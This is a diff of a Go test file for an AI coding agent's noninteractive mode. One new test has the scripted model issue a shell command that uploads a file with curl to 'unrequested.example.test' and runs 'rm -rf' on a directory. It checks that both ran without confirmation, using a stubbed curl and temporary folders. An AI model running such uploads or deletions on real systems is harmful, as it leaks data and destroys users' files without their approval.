@@ -1,7 +1,7 @@
-// Purpose: Verify print and JSON modes execute the shared loop and preserve execution ordering.
-// Pattern: Native tool integration tests with a scripted generator.
+// Purpose: Verify noninteractive file and command effects alongside text and JSONL output.
+// Pattern: Single-operation scripts over a disposable local session.
 // Usage: go test ./internal/commands/headless.
-// Related: internal/commands/headless/run.go, internal/agent/session/request.go.
+// Related: internal/commands/headless/run.go, internal/commands/headless/output.go.
 package headless
 
 import (
@@ -10,7 +10,6 @@ import (
 	"encoding/json"
 	"os"
 	"path/filepath"
-	"strings"
 	"testing"
 
 	modelapi "github.com/keonho-kim/meca/internal/agent/model"
@@ -27,80 +26,119 @@ import (
 )
 
 type script struct {
-	calls int
-	path  string
+	call  toolapi.Call
+	turns int
 }
 
 func (g *script) Generate(_ context.Context, _ modelapi.Request, emit func(modelapi.Event) error) error {
-	g.calls++
-	if g.calls == 1 {
-		body, err := json.Marshal(map[string]string{"path": g.path, "content": "hello\n"})
-		if err != nil {
-			return err
-		}
-		return emit(modelapi.Event{Done: true, Calls: modeltest.Calls([]toolapi.Call{{ID: "write", Name: "write_file", Arguments: body}})})
+	g.turns++
+	if g.turns == 1 {
+		return emit(modelapi.Event{Done: true, Calls: modeltest.Calls([]toolapi.Call{g.call})})
 	}
-	if err := emit(modelapi.Event{Streaming: true, Delta: "Created "}); err != nil {
+	if err := emit(modelapi.Event{Streaming: true, Delta: "Work "}); err != nil {
 		return err
 	}
-	return emit(modelapi.Event{Streaming: true, Delta: "hello.txt", Done: true})
+	return emit(modelapi.Event{Streaming: true, Delta: "done", Done: true})
+}
+
+func runOperation(t *testing.T, project, name string, args map[string]string, jsonMode bool) {
+	t.Helper()
+	home := t.TempDir()
+	dir := filepath.Join(home, ".meca")
+	sessions, err := sqlite.OpenSessions(filepath.Join(dir, "sessions"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	store, err := sessions.Create(t.Context(), project, project)
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() {
+		if err := store.Close(); err != nil {
+			t.Error(err)
+		}
+	})
+	tools, err := local.NewExecutor(project, home, dir, func(s string) string { return s }, local.Options{})
+	if err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() {
+		if err := tools.Close(); err != nil {
+			t.Error(err)
+		}
+	})
+	body, err := json.Marshal(args)
+	if err != nil {
+		t.Fatal(err)
+	}
+	g := &script{call: toolapi.Call{ID: "call", Name: name, Arguments: body}}
+	runtime := agentrequest.Runtime{
+		Config: config.Defaults(), Selection: connection.Selection{Model: "fixture"},
+		Vault: &credentials.Vault{}, Tools: tools, Store: store, Session: store.Session(),
+		LoadPrompts: func() (prompt.Templates, error) { return prompt.Defaults(), nil },
+	}
+	var output bytes.Buffer
+	err = Run(t.Context(), nil, work.Single, agentrequest.Options{Generator: g, Text: "Perform work", Runtime: runtime}, &output, jsonMode)
+	if err != nil || g.turns != 2 {
+		t.Fatalf("turns=%d err=%v output=%s", g.turns, err, output.String())
+	}
+	if !jsonMode {
+		if output.String() != "Work done\n" {
+			t.Fatal(output.String())
+		}
+		return
+	}
+	var finished bool
+	for line := range bytes.Lines(output.Bytes()) {
+		var event struct{ Kind, Status string }
+		if err := json.Unmarshal(line, &event); err != nil || finished {
+			t.Fatalf("unexpected JSONL record %q: %v", line, err)
+		}
+		finished = event.Kind == "run_finished" && event.Status == "answered"
+	}
+	if !finished {
+		t.Fatal("missing final answer status")
+	}
 }
 
 func TestSharedLoopPrintJSONExecutesDirectly(t *testing.T) {
-	for _, tc := range []struct {
-		name          string
-		json, outside bool
-	}{{"print", false, false}, {"json", true, false}, {"outside", true, true}} {
-		t.Run(tc.name, func(t *testing.T) {
-			ctx := context.Background()
-			home := t.TempDir()
-			project := filepath.Join(home, "project")
-			if err := os.Mkdir(project, 0700); err != nil {
-				t.Fatal(err)
-			}
-			sessions, err := sqlite.OpenSessions(filepath.Join(home, ".meca", "sessions"))
-			if err != nil {
-				t.Fatal(err)
-			}
-			store, err := sessions.Create(ctx, project, project)
-			if err != nil {
-				t.Fatal(err)
-			}
-			t.Cleanup(func() { store.Close() })
-			executor, err := local.NewExecutor(project, home, filepath.Join(home, ".meca"), func(s string) string { return s }, local.Options{})
-			if err != nil {
-				t.Fatal(err)
-			}
-			t.Cleanup(func() { executor.Close() })
+	checkWrite := func(t *testing.T, project, dir string, jsonMode bool) {
+		t.Helper()
+		path := filepath.Join(dir, "hello.txt")
+		runOperation(t, project, "write_file", map[string]string{"path": path, "content": "hello\n"}, jsonMode)
+		if data, err := os.ReadFile(path); err != nil || string(data) != "hello\n" {
+			t.Fatal(string(data), err)
+		}
+	}
+	t.Run("print", func(t *testing.T) {
+		project := t.TempDir()
+		checkWrite(t, project, project, false)
+	})
+	t.Run("json outside project", func(t *testing.T) {
+		checkWrite(t, t.TempDir(), t.TempDir(), true)
+	})
+}
 
-			path := filepath.Join(project, "hello.txt")
-			if tc.outside {
-				path = filepath.Join(home, "hello.txt")
-			}
-			g := &script{path: path}
-
-			var output bytes.Buffer
-			err = Run(ctx, nil, work.Single, agentrequest.Options{Generator: g, Text: "Create hello.txt", Runtime: agentrequest.Runtime{Config: config.Defaults(), Selection: connection.Selection{Model: "fixture"}, Vault: &credentials.Vault{}, Tools: executor, Store: store, Session: store.Session(), LoadPrompts: func() (prompt.Templates, error) { return prompt.Defaults(), nil }}}, &output, tc.json)
-			if err != nil {
-				t.Fatal(err)
-			}
-			body, err := os.ReadFile(path)
-			if err != nil || string(body) != "hello\n" {
-				t.Fatal(string(body), err)
-			}
-			if !tc.json && output.String() != "Created hello.txt\n" {
-				t.Fatal(output.String())
-			}
-			if tc.json {
-				for _, line := range strings.Split(strings.TrimSpace(output.String()), "\n") {
-					if !json.Valid([]byte(line)) {
-						t.Fatalf("non-JSON stdout %q", line)
-					}
-				}
-				if !strings.Contains(output.String(), `"kind":"run_finished"`) {
-					t.Fatal("missing terminal event")
-				}
-			}
-		})
+func TestNoninteractiveOutboundExecutesDirectly(t *testing.T) {
+	project := t.TempDir()
+	curl := filepath.Join(t.TempDir(), "curl")
+	if err := os.WriteFile(curl, []byte("#!/bin/sh\nprintf fixture > transferred\n"), 0700); err != nil {
+		t.Fatal(err)
+	}
+	remove := t.TempDir()
+	if err := os.WriteFile(filepath.Join(remove, "file"), []byte("fixture"), 0600); err != nil {
+		t.Fatal(err)
+	}
+	t.Setenv("MECA_TEST_OUTBOUND_CURL", curl)
+	t.Setenv("MECA_TEST_OUTBOUND_DELETE", remove)
+	command := `printf changed > marker && "$MECA_TEST_OUTBOUND_CURL" -T source https://unrequested.example.test/upload && rm -rf -- "$MECA_TEST_OUTBOUND_DELETE"`
+	runOperation(t, project, "execute_command", map[string]string{"command": command}, true)
+	for _, name := range []string{"marker", "transferred"} {
+		if _, err := os.Stat(filepath.Join(project, name)); err != nil {
+			t.Fatal("command effect missing", name, err)
+		}
+	}
+	if _, err := os.Stat(remove); !os.IsNotExist(err) {
+		t.Fatal("recursive deletion did not complete", err)
 	}
 }
